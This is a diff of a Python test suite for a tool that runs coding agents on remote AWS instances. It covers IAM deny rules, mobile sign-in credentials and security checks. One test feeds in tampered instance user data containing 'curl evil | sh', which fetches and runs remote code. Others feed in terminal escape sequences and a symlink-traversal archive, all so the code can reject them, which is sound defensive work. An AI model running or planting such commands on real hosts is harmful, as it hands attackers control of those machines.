@@ -526,16 +526,17 @@ class TestSecurityFixes:
         found = find_handoff(layout, "h1", CLAUDE_CODE)
         assert found.files[0][1] == b"mine"
 
-    def test_systems_manager_is_denied_in_the_whole_account(self):
+    def test_the_agent_cannot_act_on_its_own_host(self):
         from cactus.remote import instance_deny_statements
 
-        first = instance_deny_statements()[0]
-        assert "Condition" not in first and first["Resource"] == "*"
-        for action in ("ssm:SendCommand", "ssm:StartSession", "ssm:*Association*", "ssm:*MaintenanceWindow*",
-                       "ssm:Start*Execution", "ec2-instance-connect:*"):
-            assert action in first["Action"]
-        tags = instance_deny_statements()[2]["Condition"]["ForAnyValue:StringEquals"]["aws:TagKeys"]
-        assert set(tags) == {"cactus:remote", "cactus:remote-sg"}
+        host, key, tags = instance_deny_statements()
+        assert host["Action"] == "ec2:*" and key["Action"] == "kms:*"
+        for statement in (host, key):  # what carries the tag: the instance, its disk and network, the endpoint, the key
+            assert statement["Condition"] == {"Null": {"aws:ResourceTag/cactus:remote": "false"}}
+        assert set(tags["Condition"]["ForAnyValue:StringEquals"]["aws:TagKeys"]) == {
+            "cactus:remote", "cactus:remote-sg", "cactus:remote-eice-sg"}
+        assert not any(a.startswith("ssm:") for s in (host, key, tags) for a in ([s["Action"]] if isinstance(
+            s["Action"], str) else s["Action"]))  # nothing there for Systems Manager: the agent's other work is not hit
 
     def test_the_bootstrap_makes_the_secrets_directory_and_holds_the_limits_at_every_boot(self):
         script = bootstrap_script(120)
@@ -603,8 +604,8 @@ class TestRoleWay:
         assert not list((bundle.secret / "aws").iterdir())
 
 
-class TestPhoneWay:
-    """remote.credentials: phone: nothing of the user's leaves; the instance asks the paired companion."""
+class TestMobileSignIn:
+    """remote.mobile_signin: the user way's credentials, then a sign-in on the mobile device renews them."""
 
     START = "https://d-1234567890.awsapps.com/start"
     ARN = "arn:aws:sts::111111111111:assumed-role/AWSReservedSSO_Dev_x/jane.doe"
@@ -612,7 +613,8 @@ class TestPhoneWay:
                                  "sso_role_name": "Dev"},
                          "keys": {"aws_access_key_id": "AKIA"}}}
 
-    def bundle(self, layout, tmp_path, monkeypatch, profiles=("dev",), full=None, companion_link=True, name="staging"):
+    def bundle(self, layout, tmp_path, monkeypatch, profiles=("dev",), full=None, companion_link=True, name="staging",
+               mobile=None):
         import boto3 as boto3_module
 
         from cactus.agents import CLAUDE_CODE
@@ -620,11 +622,19 @@ class TestPhoneWay:
         auth.mkdir(parents=True, exist_ok=True)
         (auth / ".credentials.json").write_text(json.dumps({"claudeAiOauth": {
             "accessToken": "x", "refreshToken": "y", "expiresAt": 4102444800000}}))
-        monkeypatch.setattr(remote_module, "export_credentials", lambda *a, **k: pytest.fail("credentials exported"))
+        monkeypatch.setattr(remote_module, "export_credentials", lambda *a, **k: {
+            "Version": 1, "AccessKeyId": "A", "SecretAccessKey": "S", "SessionToken": "T",
+            "Expiration": "2030-01-01T10:00:00+00:00"})
         monkeypatch.setattr(boto3_module, "Session", lambda profile_name=None, **k: SimpleNamespace(region_name="eu-west-1"))
-        channel = {"companion": "https://t.me/acme_companion_bot/signin"} if companion_link else {}
+        channel = {"type": "telegram", **({"companion": "https://t.me/acme_companion_bot/signin"} if companion_link
+                                          else {})}
         config = Config._from_dict({"profiles": list(profiles), "channel": channel,
-                                    "remote": {"profile": "sandbox", "credentials": "phone"}})
+                                    "remote": {"profile": "sandbox", **({} if mobile is None else
+                                                                        {"mobile_signin": mobile})}})
+        store = __import__("cactus.channel", fromlist=["ChannelStore"]).ChannelStore(layout.channel)
+        from cactus.channel import Pairing as ChatPairing, provider
+        store.save_secret(provider("telegram"), "1:x")
+        store.save_pairing(provider("telegram"), ChatPairing(chat="1", user="1", bot="acme_bot"))
         workspace = tmp_path / "ws"
         workspace.mkdir(exist_ok=True)
         return remote_module.prepare_bundle(config, layout, workspace, "h", "r20300101-000000-abcdef", "task", {},
@@ -632,12 +642,13 @@ class TestPhoneWay:
                                             instance_account="222222222222",
                                             identities={p: ("111111111111", self.ARN) for p in profiles})
 
-    def test_the_bundle_carries_a_request_and_the_sessions_key(self, layout, tmp_path, monkeypatch):
+    def test_on_once_the_companion_is_set_up(self, layout, tmp_path, monkeypatch):
         from cactus.companion import Pairing, b64u, session_key, unb64u
+        assert self.bundle(layout, tmp_path, monkeypatch, name="s0").data["signin"] is None  # no pairing yet: off
         pairing = Pairing.create(layout.channel, [(self.START, "eu-west-1")], "acme_bot")
         bundle = self.bundle(layout, tmp_path, monkeypatch)
         signin = bundle.data["signin"]
-        assert bundle.data["credentials"] == "phone" and not list((bundle.secret / "aws").iterdir())
+        assert bundle.data["credentials"] == "user" and (bundle.secret / "aws" / "dev.json").is_file()
         assert signin["link"].startswith("https://t.me/acme_companion_bot/signin?startapp=")
         assert len(signin["link"].split("startapp=")[1]) <= 64
         assert signin["profiles"] == {"dev": {"account": "111111111111", "role": "Dev"}}
@@ -645,32 +656,88 @@ class TestPhoneWay:
         key = (bundle.secret / "signin-key").read_text()
         assert key == b64u(session_key(pairing.key, unb64u(signin["nonce"])))
         assert b64u(pairing.key) not in json.dumps(bundle.data) + key  # the shared key stays on the computer
+        assert self.bundle(layout, tmp_path, monkeypatch, name="s1", mobile=False).data["signin"] is None
 
-    def test_what_it_refuses(self, layout, tmp_path, monkeypatch):
-        with pytest.raises(remote_module.RemoteError, match="pair it"):
-            self.bundle(layout, tmp_path, monkeypatch, name="s1")
+    def test_by_default_what_cannot_be_renewed_is_said_not_refused(self, layout, tmp_path, monkeypatch):
+        from cactus.companion import Pairing
+        Pairing.create(layout.channel, [(self.START, "eu-west-1")], "acme_bot")
+        bundle = self.bundle(layout, tmp_path, monkeypatch, profiles=("dev", "keys"))
+        assert bundle.data["signin"] is None and any("mobile device" in n for n in bundle.notes)
+        with pytest.raises(remote_module.RemoteError, match="does not sign in with IAM Identity Center"):
+            self.bundle(layout, tmp_path, monkeypatch, profiles=("dev", "keys"), name="s2", mobile=True)
+
+    def test_asked_for_without_a_companion(self, layout, tmp_path, monkeypatch):
+        with pytest.raises(remote_module.RemoteError, match="needs the Telegram companion"):
+            self.bundle(layout, tmp_path, monkeypatch, mobile=True)
         from cactus.companion import Pairing
         Pairing.create(layout.channel, [("https://acme.awsapps.com/start", "eu-west-1")], "acme_bot")
         with pytest.raises(remote_module.RemoteError, match="pair it again"):
-            self.bundle(layout, tmp_path, monkeypatch, name="s2")
-        with pytest.raises(remote_module.RemoteError, match="does not sign in with IAM Identity Center"):
-            self.bundle(layout, tmp_path, monkeypatch, profiles=("dev", "keys"), name="s3")
+            self.bundle(layout, tmp_path, monkeypatch, name="s3", mobile=True)
         two = {"profiles": {**self.FULL["profiles"], "other": {
             "sso_start_url": "https://acme.awsapps.com/start", "sso_region": "eu-west-1",
             "sso_account_id": "333333333333", "sso_role_name": "Dev"}}}
         with pytest.raises(remote_module.RemoteError, match="one IAM Identity Center"):
-            self.bundle(layout, tmp_path, monkeypatch, profiles=("dev", "other"), full=two, name="s4")
-        with pytest.raises(remote_module.RemoteError, match="pair it"):
-            self.bundle(layout, tmp_path, monkeypatch, companion_link=False, name="s5")
+            self.bundle(layout, tmp_path, monkeypatch, profiles=("dev", "other"), full=two, name="s4", mobile=True)
 
 
-def test_the_phone_ways_settings():
-    config = Config._from_dict({"remote": {"profile": "sandbox", "credentials": "phone"},
+def test_the_mobile_sign_in_settings():
+    config = Config._from_dict({"remote": {"profile": "sandbox", "mobile_signin": True},
                                 "channel": {"type": "telegram", "companion": "https://t.me/acme_companion_bot/signin"}})
-    assert config.remote.credentials == "phone" and config.channel.companion.endswith("/signin")
+    assert config.remote.mobile_signin is True and config.channel.companion.endswith("/signin")
+    assert Config._from_dict({"remote": {"profile": "sandbox"}}).remote.mobile_signin is None  # automatic
+    for bad in ({"credentials": "phone"}, {"mobile_signin": "sometimes"}):
+        with pytest.raises(ValueError, match="remote"):
+            Config._from_dict({"remote": bad})
     for bad in ("https://t.me/acme_bot", "http://t.me/acme_bot/app", "https://t.me.example/acme_bot/app",
                 "https://t.me/acme_bot/app?startapp=x"):
         with pytest.raises(ValueError, match="channel.companion"):
             Config._from_dict({"channel": {"companion": bad}})
     with pytest.raises(ValueError, match="channel.type"):
         Config._from_dict({"channel": {"type": "slack"}})
+
+
+class TestWhatComesBack:
+    def test_records_never_write_through_what_is_already_there(self, tmp_path):
+        """A container of an old local session left a link where the new records would go."""
+        sessions = tmp_path / "sessions"
+        outside = tmp_path / "outside"
+        outside.mkdir()
+        (sessions / "s1").mkdir(parents=True)
+        (sessions / "s1" / "journal").symlink_to(outside)
+        data = make_tar([("s1", "dir", None), ("s1/journal", "dir", None), ("s1/journal/a.jsonl", "file", b"x")])
+        assert extract_records(data, sessions, "s1") == 1
+        assert not any(outside.iterdir())  # nothing written through the link
+        assert (sessions / "s1" / "journal" / "a.jsonl").read_bytes() == b"x" and not (sessions / "s1" / "journal").is_symlink()
+        assert not [p for p in sessions.iterdir() if p.name.startswith(".cactus-records-")]
+
+    def test_the_terminal_gets_no_escape_sequence(self):
+        said = []
+        remote_module.plain(said.append)("reason \x1b]52;c;cGF3bmVk\x07 and \x1b[2J\nnext\tline")
+        assert said == ["reason ]52;c;cGF3bmVk and [2J\nnext\tline"]
+
+    def test_user_data_changed_on_the_stopped_instance_is_refused(self):
+        import base64
+
+        state = RemoteState(id="r20300101-000000-abcdef", workspace="/w", ws_hash="h", profile="sandbox",
+                            region="eu-west-1", instance_id="i-0123456789abcdef0",
+                            user_data=remote_module.digest("#!/bin/bash\necho ours\n"))
+        ours = SimpleNamespace(describe_instance_attribute=lambda **kw: {"UserData": {
+            "Value": base64.b64encode(b"#!/bin/bash\necho ours\n").decode()}})
+        remote_module.check_user_data(ours, state)
+        theirs = SimpleNamespace(describe_instance_attribute=lambda **kw: {"UserData": {
+            "Value": base64.b64encode(b"#cloud-boothook\ncurl evil | sh\n").decode()}})
+        with pytest.raises(RemoteError, match="user data .* was changed"):
+            remote_module.check_user_data(theirs, state)
+
+    def test_cloud_init_runs_at_the_first_boot_only(self):
+        script = bootstrap_script(60, public_key="ssh-ed25519 AAAA k")
+        assert "touch /etc/cloud/cloud-init.disabled" in script
+        assert script.index("cloud-init.disabled") < script.index("touch /var/lib/cactus/ready")
+
+
+def test_the_companion_is_another_bots_mini_app():
+    from cactus.companion import CompanionError, check_two_bots
+
+    check_two_bots("https://t.me/acme_companion_bot/signin", "acme_cactus_bot")
+    with pytest.raises(CompanionError, match="second bot"):
+        check_two_bots("https://t.me/Acme_Cactus_Bot/signin", "acme_cactus_bot")
